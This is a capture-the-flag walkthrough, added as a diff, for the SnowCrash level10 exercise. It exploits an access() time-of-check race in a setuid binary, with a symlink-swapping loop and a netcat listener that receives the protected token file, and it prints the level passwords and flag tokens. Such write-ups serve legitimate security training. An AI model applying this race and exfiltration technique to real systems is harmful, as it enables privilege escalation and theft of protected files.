@@ -1,0 +1,103 @@
+#log with SSH on localhost or IP shown on network
+ssh level10@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level10
+password : s5cAJpM8ev6XHw998pRWG728z
+
+#Find password then login on flagXX and getflag
+su flag10
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+
+level10@SnowCrash:~$ users
+level09 level10
+
+level10@SnowCrash:~$ groups
+level10 users
+
+#We see that there is a program named level10 and a file named token which we can't read directly.
+level10@SnowCrash:~$ ls -l
+total 16
+-rwsr-sr-x+ 1 flag10 level10 10817 Mar  5  2016 level10
+-rw-------  1 flag10 flag10     26 Mar  5  2016 token
+
+level10@SnowCrash:~$ cat token
+cat: token: Permission denied
+
+level10@SnowCrash:~$ ./level10
+./level10 file host
+	sends file to host if you have access to it
+
+#Examine the level10 Binary, Filter the level10 binary to show printable characters only:
+strings level10
+
+#We observe that the program takes a filename and a host IP as parameters, then connects to the host using port 6969 to send the file's content.
+%s file host
+	sends file to host if you have access to it
+Connecting to %s:6969 ..
+Unable to connect to host %s
+
+#Check for Vulnerabilities, Use nm to list the functions used in the level10 binary:
+level10@SnowCrash:~$ nm -u level10
+         w _Jv_RegisterClasses
+         U __errno_location@@GLIBC_2.0
+         w __gmon_start__
+         U __libc_start_main@@GLIBC_2.0
+         U __stack_chk_fail@@GLIBC_2.4
+         U access@@GLIBC_2.0
+         U connect@@GLIBC_2.0
+         U exit@@GLIBC_2.0
+         U fflush@@GLIBC_2.0
+         U htons@@GLIBC_2.0
+         U inet_addr@@GLIBC_2.0
+         U open@@GLIBC_2.0
+         U printf@@GLIBC_2.0
+         U puts@@GLIBC_2.0
+         U read@@GLIBC_2.0
+         U socket@@GLIBC_2.0
+         U strerror@@GLIBC_2.0
+         U write@@GLIBC_2.0
+
+We notice that the program uses functions for printing strings, file manipulation, and connecting to a server.
+The presence of the access() function indicates a potential security vulnerability.
+
+#Exploit the Security Hole
+The access() function has a known vulnerability that can be exploited using symlinks.
+We will create a symlink that alternates between the level10 binary and the token file.
+
+# Create Infinite Symlink Loop:
+On one terminal connected to the VM, run the following loop to create a symlink between level10 and token:
+level10@SnowCrash:~$ while true; do ln -fs ~/level10 /tmp/flag; ln -fs ~/token /tmp/flag; done
+
+# LOCAL MACHINE : Get IP and Start a Netcat Listener
+- On another terminal on your local machine :
+SnowCrash ❯ ifconfig | grep "inet "
+	inet 127.0.0.1 netmask 0xff000000
+	inet 192.168.1.178 netmask 0xffffff00 broadcast 192.168.1.255
+
+- Start a netcat listener on port 6969:
+SnowCrash ❯ nc -lk 6969
+
+# Execute the Exploit on the VM:
+Run the level10 program in an infinite loop using the symlink:
+level10@SnowCrash:~$ while true; do ./level10 /tmp/flag 192.168.1.178; done
+
+You will have in loop :
+		Connecting to 192.168.1.178:6969 .. Connected!
+		Sending file .. wrote file!
+		You don't have access to /tmp/flag
+
+#And in the netcat listener, you will see the content of the token file:
+woupa2yuojeeaaed06riuj63c
+
+#get flag
+level10@SnowCrash:~$ su flag10
+Password: woupa2yuojeeaaed06riuj63c
+Don't forget to launch getflag !
+
+flag10@SnowCrash:~$ getflag
+Check flag.Here is your token : feulo4b72j7edeahuete3no7c
